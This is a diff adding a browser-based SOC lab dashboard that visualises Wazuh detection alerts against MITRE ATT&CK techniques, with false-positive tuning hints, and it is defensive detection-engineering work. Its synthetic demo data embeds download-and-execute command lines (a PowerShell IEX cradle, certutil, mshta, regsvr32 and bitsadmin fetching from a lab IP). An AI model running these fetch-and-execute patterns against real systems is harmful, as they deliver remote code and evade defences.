@@ -1,0 +1,251 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SOC Lab Detections Dashboard | Imad Mourafik</title>
+<style>
+:root{--bg:#0d1117;--panel:#161b22;--line:#30363d;--text:#e6edf3;--muted:#8b949e;--accent:#58a6ff;--red:#f85149;--orange:#d29922;--yellow:#e3b341;--green:#3fb950}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--text);font:14px/1.5 -apple-system,BlinkMacSystemFont,"Segoe UI",Helvetica,Arial,sans-serif}
+header{padding:20px 24px;border-bottom:1px solid var(--line);display:flex;flex-wrap:wrap;gap:12px;align-items:center;justify-content:space-between}
+h1{font-size:18px;margin:0}
+h1 small{display:block;color:var(--muted);font-weight:400;font-size:13px}
+.actions{display:flex;gap:8px;flex-wrap:wrap}
+button,label.btn{background:var(--panel);color:var(--text);border:1px solid var(--line);border-radius:6px;padding:6px 12px;font:inherit;cursor:pointer}
+button:hover,label.btn:hover{border-color:var(--accent)}
+main{padding:20px 24px;max-width:1200px;margin:0 auto}
+.notice{border:1px dashed var(--line);border-radius:8px;padding:28px;text-align:center;color:var(--muted)}
+.banner{background:#1f2a37;border:1px solid #2f4a6b;border-radius:6px;padding:8px 12px;margin-bottom:16px;color:#c9d7e8;font-size:13px}
+.kpis{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:12px;margin-bottom:16px}
+.kpi{background:var(--panel);border:1px solid var(--line);border-radius:8px;padding:12px 14px}
+.kpi b{display:block;font-size:24px}
+.kpi span{color:var(--muted);font-size:12px}
+.grid{display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-bottom:16px}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:8px;padding:14px;min-width:0}
+.card h2{font-size:14px;margin:0 0 10px}
+.bar{display:grid;grid-template-columns:minmax(0,280px) 1fr 30px;gap:8px;align-items:center;margin:6px 0;font-size:13px}
+.bar .track{background:#21262d;border-radius:4px;height:10px}
+.bar .fill{height:10px;border-radius:4px}
+.bar .name{white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.bar .name em{color:var(--muted);font-style:normal;font-size:11px}
+.tiles{display:grid;grid-template-columns:repeat(auto-fill,minmax(150px,1fr));gap:8px}
+.tile{border:1px solid var(--line);border-radius:6px;padding:8px;font-size:12px;background:#0f141a}
+.tile b{display:block;font-size:13px}
+.tile.hit{border-color:var(--red);background:#2a1517}
+.tile span{color:var(--muted)}
+svg text{fill:var(--muted);font-size:10px}
+table{width:100%;border-collapse:collapse;font-size:13px}
+th,td{text-align:left;padding:7px 8px;border-bottom:1px solid var(--line);vertical-align:top}
+th{color:var(--muted);font-weight:500}
+tr.ev{cursor:pointer}
+tr.ev:hover{background:#1c2128}
+.lvl{display:inline-block;min-width:26px;text-align:center;border-radius:10px;padding:0 6px;font-size:11px;border:1px solid}
+.l-crit{color:var(--red);border-color:var(--red)}
+.l-high{color:var(--orange);border-color:var(--orange)}
+.l-med{color:var(--yellow);border-color:var(--yellow)}
+.l-low{color:var(--muted);border-color:var(--line)}
+.tag{display:inline-block;border-radius:10px;padding:0 8px;margin:1px 2px 1px 0;font-size:11px;border:1px solid var(--line);color:var(--muted)}
+.tag.fp{color:var(--green);border-color:var(--green)}
+.detail td{background:#0f141a;white-space:pre-wrap;word-break:break-word;font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:12px}
+.filters{display:flex;gap:8px;align-items:center;margin-bottom:8px;flex-wrap:wrap}
+select,input[type=search]{background:var(--bg);color:var(--text);border:1px solid var(--line);border-radius:6px;padding:5px 8px;font:inherit}
+.muted{color:var(--muted)}
+.note{font-size:12px;color:var(--muted);margin-top:8px}
+footer{color:var(--muted);font-size:12px;padding:16px 24px;text-align:center}
+a{color:var(--accent)}
+@media(max-width:800px){.grid{grid-template-columns:1fr}.bar{grid-template-columns:minmax(0,1fr) 80px 24px}table{display:block;overflow-x:auto}}
+</style>
+</head>
+<body>
+<header>
+  <h1>SOC Lab Detections Dashboard<small>Wazuh alerts from the detection engineering lab, with MITRE ATT&amp;CK coverage</small></h1>
+  <div class="actions">
+    <label class="btn">Open alerts.json<input id="file" type="file" accept=".json,.jsonl,.log,.txt" hidden></label>
+    <button id="demo">Load demo data</button>
+  </div>
+</header>
+<main>
+  <div id="empty" class="notice">Open a Wazuh <code>alerts.json</code> export (one JSON alert per line, or an array), or load the demo data.<br><span class="muted">Everything runs in your browser. Nothing is uploaded.</span></div>
+  <div id="view" hidden>
+    <div id="banner" class="banner" hidden></div>
+    <div class="kpis" id="kpis"></div>
+    <div class="grid">
+      <div class="card"><h2>Alerts by lab rule</h2><div id="byrule"></div></div>
+      <div class="card"><h2>Alerts over time <span class="muted">(red = level 12+)</span></h2><div id="timeline"></div></div>
+    </div>
+    <div class="card" style="margin-bottom:16px"><h2>ATT&amp;CK coverage <span class="muted">(red = fired in this data, grey = rule exists but did not fire)</span></h2><div class="tiles" id="tiles"></div></div>
+    <div class="grid">
+      <div class="card"><h2>Hosts</h2><div id="hosts"></div></div>
+      <div class="card"><h2>Tuning candidates</h2><div id="tuning"></div></div>
+    </div>
+    <div class="card">
+      <h2>Alerts</h2>
+      <div class="filters">
+        <select id="fhost"><option value="">All hosts</option></select>
+        <select id="flevel"><option value="8" selected>Level 8+ (lab rules)</option><option value="0">All levels</option><option value="12">Level 12+</option></select>
+        <input id="fq" type="search" placeholder="Search description or command line">
+        <span id="count" class="muted"></span>
+      </div>
+      <table><thead><tr><th>Time (UTC)</th><th>Host</th><th>Level</th><th>Rule</th><th>Description</th><th>ATT&amp;CK</th></tr></thead><tbody id="rows"></tbody></table>
+    </div>
+  </div>
+</main>
+<footer>Part of <a href="https://github.com/mourafik07/soc-detection-engineering-lab">soc-detection-engineering-lab</a> · Imad Mourafik</footer>
+<script>
+// Lab rules (detections/wazuh/local_rules.xml)
+const RULES = {
+  100100: ["PowerShell encoded command", ["T1059.001","T1027"], 10],
+  100101: ["PowerShell download cradle", ["T1105","T1059.001"], 10],
+  100102: ["Hidden window + execution policy bypass", ["T1059.001","T1564.003"], 8],
+  100103: ["Download-and-execute in script block", ["T1059.001","T1105"], 10],
+  100110: ["AMSI bypass strings in script block", ["T1562.001"], 12],
+  100120: ["certutil download", ["T1105"], 10],
+  100121: ["certutil decode", ["T1140"], 8],
+  100130: ["mshta remote or inline script", ["T1218.005"], 10],
+  100131: ["regsvr32 remote scriptlet", ["T1218.010"], 10],
+  100132: ["rundll32 script or user-path DLL", ["T1218.011"], 10],
+  100133: ["bitsadmin transfer", ["T1197","T1105"], 9],
+  100140: ["Office app spawned shell or LOLBin", ["T1204.002","T1566.001"], 12],
+  100190: ["3+ techniques on one host in 10 min", [], 14],
+};
+const TECH = {"T1059.001":"PowerShell","T1027":"Obfuscated Files","T1105":"Ingress Tool Transfer","T1564.003":"Hidden Window","T1562.001":"Disable or Modify Tools","T1140":"Deobfuscate/Decode","T1218.005":"Mshta","T1218.010":"Regsvr32","T1218.011":"Rundll32","T1197":"BITS Jobs","T1204.002":"Malicious File","T1566.001":"Spearphishing Attachment"};
+const KNOWN_FP_PARENTS = ["ccmexec.exe", "intunemanagementextension.exe"];
+let alerts = [];
+const $ = id => document.getElementById(id);
+const esc = s => String(s ?? "").replace(/[&<>"]/g, c => ({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;"}[c]));
+const fmt = d => d.toISOString().replace("T"," ").slice(5,19);
+const lvlClass = l => l >= 12 ? "l-crit" : l >= 10 ? "l-high" : l >= 7 ? "l-med" : "l-low";
+
+function normalise(o){
+  const a = o._source || o;
+  if (!a || !a.rule || !a.timestamp) return null;
+  const ed = a.data?.win?.eventdata || {};
+  return {
+    t: new Date(a.timestamp), id: Number(a.rule.id), level: Number(a.rule.level || 0),
+    desc: a.rule.description || "", mitre: a.rule.mitre?.id || RULES[a.rule.id]?.[1] || [],
+    host: a.agent?.name || a.data?.win?.system?.computer || "unknown",
+    cmd: ed.commandLine || ed.scriptBlockText || "", image: ed.image || "", parent: ed.parentImage || "",
+  };
+}
+function parse(text){
+  let items = [];
+  const tr = text.trim();
+  if (tr.startsWith("[")) { try { items = JSON.parse(tr); } catch {} }
+  else for (const line of tr.split(/\r?\n/)) { try { items.push(JSON.parse(line)); } catch {} }
+  if (items.hits?.hits) items = items.hits.hits;
+  return items.map(normalise).filter(Boolean).sort((a,b) => a.t - b.t);
+}
+const isFP = a => KNOWN_FP_PARENTS.some(p => a.parent.toLowerCase().endsWith(p));
+
+function load(text, demo){
+  alerts = typeof text === "string" ? parse(text) : text;
+  if (!alerts.length) { alert("No Wazuh alerts found in that file."); return; }
+  $("empty").hidden = true; $("view").hidden = false;
+  $("banner").hidden = !demo;
+  $("banner").innerHTML = "Showing <b>demo data</b>: synthetic Wazuh alerts shaped like the lab's test commands (one lab session plus a day of normal admin noise), not a capture from a real environment.";
+  render();
+}
+
+function render(){
+  const lab = alerts.filter(a => RULES[a.id]);
+  const hosts = [...new Set(alerts.map(a => a.host))];
+  const techSeen = new Set(lab.flatMap(a => a.mitre));
+  const fps = lab.filter(isFP);
+  $("kpis").innerHTML = [[alerts.length,"alerts"],[lab.length,"from lab rules"],[hosts.length,"hosts"],[techSeen.size+" / "+Object.keys(TECH).length,"ATT&CK techniques fired"],[Math.max(0,...alerts.map(a=>a.level)),"highest level"],[fps.length,"likely false positives"]]
+    .map(([v,l]) => `<div class="kpi"><b>${v}</b><span>${l}</span></div>`).join("");
+
+  const counts = Object.keys(RULES).map(id => [Number(id), lab.filter(a => a.id == id).length]);
+  const max = Math.max(1, ...counts.map(c => c[1]));
+  $("byrule").innerHTML = counts.map(([id,n]) => `<div class="bar"><div class="name">${esc(RULES[id][0])} <em>${id}</em></div><div class="track"><div class="fill" style="width:${n/max*100}%;background:${RULES[id][2]>=12?"var(--red)":"var(--orange)"};${n?"":"display:none"}"></div></div><div>${n}</div></div>`).join("");
+
+  $("tiles").innerHTML = Object.entries(TECH).map(([t,name]) => {
+    const n = lab.filter(a => a.mitre.includes(t)).length;
+    return `<div class="tile ${n?"hit":""}"><b>${t}</b>${esc(name)}<br><span>${n} alert${n===1?"":"s"}</span></div>`;
+  }).join("");
+
+  $("hosts").innerHTML = `<table><tr><th>Host</th><th>Alerts</th><th>Lab rules</th><th>Max level</th></tr>` + hosts.map(h => {
+    const mine = alerts.filter(a => a.host === h);
+    return `<tr><td>${esc(h)}</td><td>${mine.length}</td><td>${mine.filter(a=>RULES[a.id]).length}</td><td><span class="lvl ${lvlClass(Math.max(...mine.map(a=>a.level)))}">${Math.max(...mine.map(a=>a.level))}</span></td></tr>`;
+  }).join("") + `</table>`;
+
+  const fpByRule = {};
+  for (const a of fps) (fpByRule[a.id] ||= new Set()).add(a.parent.split("\\").pop());
+  $("tuning").innerHTML = Object.keys(fpByRule).length
+    ? `<table><tr><th>Rule</th><th>Alerts</th><th>Parent process</th><th>Suggested exclusion</th></tr>` + Object.entries(fpByRule).map(([id,parents]) =>
+        `<tr><td>${id}</td><td>${fps.filter(a=>a.id==id).length}</td><td>${[...parents].map(esc).join(", ")}</td><td>Exclude on signed parent image path, not the command line; re-run the test to prove the rule still fires</td></tr>`).join("") + `</table>`
+    : `<span class="muted">No alerts from known management-tool parents.</span>`;
+  $("tuning").innerHTML += `<div class="note">Flags lab-rule alerts whose parent is a software-management agent (${KNOWN_FP_PARENTS.join(", ")}).</div>`;
+
+  drawTimeline();
+  const sel = $("fhost"), cur = sel.value;
+  sel.innerHTML = `<option value="">All hosts</option>` + hosts.map(h => `<option${h===cur?" selected":""}>${esc(h)}</option>`).join("");
+  renderRows();
+}
+
+function drawTimeline(){
+  const start = alerts[0].t.getTime(), end = alerts.at(-1).t.getTime();
+  const step = Math.max(60000, Math.ceil((end - start + 1) / 40 / 60000) * 60000), n = Math.ceil((end - start + 1) / step);
+  const lo = Array(n).fill(0), hi = Array(n).fill(0);
+  for (const a of alerts) (a.level >= 12 ? hi : lo)[Math.floor((a.t - start) / step)]++;
+  const W = 520, H = 150, pad = 22, max = Math.max(1, ...lo.map((v,i) => v + hi[i])), bw = (W - pad) / n;
+  let bars = "";
+  for (let i = 0; i < n; i++) {
+    const h1 = lo[i]/max*(H-30), h2 = hi[i]/max*(H-30);
+    bars += `<rect x="${pad+i*bw+1}" y="${H-18-h1}" width="${Math.max(1,bw-2)}" height="${h1}" fill="#58a6ff"><title>${lo[i]} alerts</title></rect><rect x="${pad+i*bw+1}" y="${H-18-h1-h2}" width="${Math.max(1,bw-2)}" height="${h2}" fill="#f85149"><title>${hi[i]} level 12+</title></rect>`;
+  }
+  const label = step >= 3600000 ? `${Math.round(step/3600000)}-hour buckets` : `${step/60000}-minute buckets`;
+  $("timeline").innerHTML = `<svg viewBox="0 0 ${W} ${H}" width="100%" role="img" aria-label="Alerts over time">${bars}<line x1="${pad}" x2="${W}" y1="${H-18}" y2="${H-18}" stroke="#30363d"/><text x="${pad}" y="${H-4}">${fmt(new Date(start))}</text><text x="${W}" y="${H-4}" text-anchor="end">${fmt(new Date(start+n*step))}</text><text x="0" y="12">${max}</text></svg><div class="muted" style="font-size:12px">${label}</div>`;
+}
+
+function renderRows(){
+  const h = $("fhost").value, lv = Number($("flevel").value), q = $("fq").value.toLowerCase();
+  const list = alerts.filter(a => (!h || a.host === h) && a.level >= lv && (!q || (a.desc + " " + a.cmd).toLowerCase().includes(q))).slice().reverse();
+  $("count").textContent = `${list.length} shown`;
+  $("rows").innerHTML = list.map(a => `<tr class="ev"><td>${fmt(a.t)}</td><td>${esc(a.host)}</td><td><span class="lvl ${lvlClass(a.level)}">${a.level}</span></td><td>${a.id}</td><td>${esc(a.desc)} ${isFP(a)?'<span class="tag fp">likely FP</span>':""}</td><td>${a.mitre.map(m=>`<span class="tag">${esc(m)}</span>`).join("")}</td></tr><tr class="detail" hidden><td colspan="6"><b>Process</b>  ${esc(a.image) || "-"}\n<b>Parent</b>   ${esc(a.parent) || "-"}\n<b>Command / script</b>\n${esc(a.cmd) || "-"}</td></tr>`).join("");
+}
+$("rows").addEventListener("click", e => { const tr = e.target.closest("tr.ev"); if (tr) tr.nextElementSibling.hidden = !tr.nextElementSibling.hidden; });
+["fhost","flevel"].forEach(id => $(id).addEventListener("change", renderRows));
+$("fq").addEventListener("input", renderRows);
+
+// ---- demo data: one lab session on WIN11-LAB + normal admin noise ----
+function demo(){
+  let seed = 11; const rnd = () => (seed = (seed * 16807) % 2147483647) / 2147483647;
+  const out = [], T0 = Date.parse("2026-03-10T08:00:00Z");
+  const PS = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe";
+  const add = (min, host, id, cmd, image, parent, descOverride, level) => out.push({
+    t: new Date(T0 + min * 60000), id, level: level ?? (RULES[id]?.[2] ?? 3), desc: descOverride || (RULES[id] ? RULES[id][0] + " on " + host : ""),
+    mitre: RULES[id]?.[1] || [], host, cmd, image, parent });
+  // normal noise: successful logons, service starts (generic Wazuh rules)
+  for (let i = 0; i < 60; i++) {
+    const host = ["WIN11-LAB","FILESRV01","WIN11-HR"][Math.floor(rnd()*3)];
+    const m = Math.floor(rnd() * 1440);
+    if (rnd() < 0.7) add(m, host, 60106, "", "", "", "Windows logon success", 3);
+    else add(m, host, 61104, "", "", "", "Service startup type was changed", 3);
+  }
+  // SCCM using encoded PowerShell on HR laptop (false positive for 100100)
+  for (const m of [95, 455, 815, 1175]) add(m, "WIN11-HR", 100100, PS + " -NoProfile -EncodedCommand JABjAG8AbgBmAGkAZwA9AEcAZQB0AC0AQwBJAE0ASQBuAHMAdABhAG4AYwBlAA==", PS, "C:\\Windows\\CCM\\CcmExec.exe");
+  // lab session 14:00-14:40 on WIN11-LAB, following simulations/test-commands.md
+  const s = 360, OFF = "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE";
+  add(s+0,  "WIN11-LAB", 100102, PS + " -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"Write-Output lab-test\"", PS, "C:\\Windows\\explorer.exe");
+  add(s+3,  "WIN11-LAB", 100100, PS + " -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIABsAGEAYgAtAHQAZQBzAHQA", PS, "C:\\Windows\\explorer.exe");
+  add(s+6,  "WIN11-LAB", 100101, PS + " -Command \"Invoke-WebRequest -Uri http://192.168.56.66:8080/test.txt -OutFile $env:TEMP\\test.txt\"", PS, "C:\\Windows\\explorer.exe");
+  add(s+7,  "WIN11-LAB", 100190, "", "", "", "Multiple attack techniques on WIN11-LAB within 10 minutes - investigate host", 14);
+  add(s+10, "WIN11-LAB", 100103, "IEX (New-Object Net.WebClient).DownloadString('http://192.168.56.66:8080/hello.ps1')", PS, "");
+  add(s+13, "WIN11-LAB", 100110, "Write-Output 'AmsiUtils lab-test'", PS, "");
+  add(s+17, "WIN11-LAB", 100120, "certutil.exe -urlcache -split -f http://192.168.56.66:8080/test.txt C:\\Users\\lab\\AppData\\Local\\Temp\\test.txt", "C:\\Windows\\System32\\certutil.exe", "C:\\Windows\\System32\\cmd.exe");
+  add(s+19, "WIN11-LAB", 100121, "certutil.exe -decode C:\\Users\\lab\\AppData\\Local\\Temp\\test.b64 C:\\Users\\lab\\AppData\\Local\\Temp\\out.txt", "C:\\Windows\\System32\\certutil.exe", "C:\\Windows\\System32\\cmd.exe");
+  add(s+19, "WIN11-LAB", 100190, "", "", "", "Multiple attack techniques on WIN11-LAB within 10 minutes - investigate host", 14);
+  add(s+24, "WIN11-LAB", 100130, "mshta.exe http://192.168.56.66:8080/hello.hta", "C:\\Windows\\System32\\mshta.exe", "C:\\Windows\\System32\\cmd.exe");
+  add(s+27, "WIN11-LAB", 100131, "regsvr32.exe /s /n /u /i:http://192.168.56.66:8080/hello.sct scrobj.dll", "C:\\Windows\\System32\\regsvr32.exe", "C:\\Windows\\System32\\cmd.exe");
+  add(s+31, "WIN11-LAB", 100133, "bitsadmin /transfer labjob /download /priority normal http://192.168.56.66:8080/test.txt C:\\Users\\lab\\AppData\\Local\\Temp\\bits.txt", "C:\\Windows\\System32\\bitsadmin.exe", "C:\\Windows\\System32\\cmd.exe");
+  add(s+31, "WIN11-LAB", 100190, "", "", "", "Multiple attack techniques on WIN11-LAB within 10 minutes - investigate host", 14);
+  add(s+38, "WIN11-LAB", 100140, "C:\\Windows\\System32\\cmd.exe /c echo lab-test", "C:\\Windows\\System32\\cmd.exe", OFF);
+  return out.sort((a,b) => a.t - b.t);
+}
+$("file").addEventListener("change", e => { const f = e.target.files[0]; if (f) f.text().then(t => load(t, false)); });
+$("demo").addEventListener("click", () => load(demo(), true));
+if (new URLSearchParams(location.search).has("demo")) load(demo(), true);
+</script>
+</body>
+</html>
